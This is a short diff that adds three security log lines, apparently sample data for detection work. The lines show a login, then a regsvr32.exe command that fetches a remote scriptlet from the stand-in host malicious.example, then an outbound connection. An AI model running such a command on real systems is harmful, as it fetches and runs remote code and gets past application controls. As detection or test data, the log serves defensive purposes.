@@ -1,0 +1,3 @@
+2026-01-22T08:01:00 HOST-22 event_type=login_success user=kpark source_ip=10.0.0.55
+2026-01-22T08:03:41 HOST-22 event_type=process_creation user=kpark process=regsvr32.exe parent_process=explorer.exe cmd="regsvr32.exe /s /u /i:http://malicious.example/a.sct scrobj.dll"
+2026-01-22T08:04:02 HOST-22 event_type=network_connection user=kpark source_ip=10.0.0.55 destination_ip=203.0.113.50
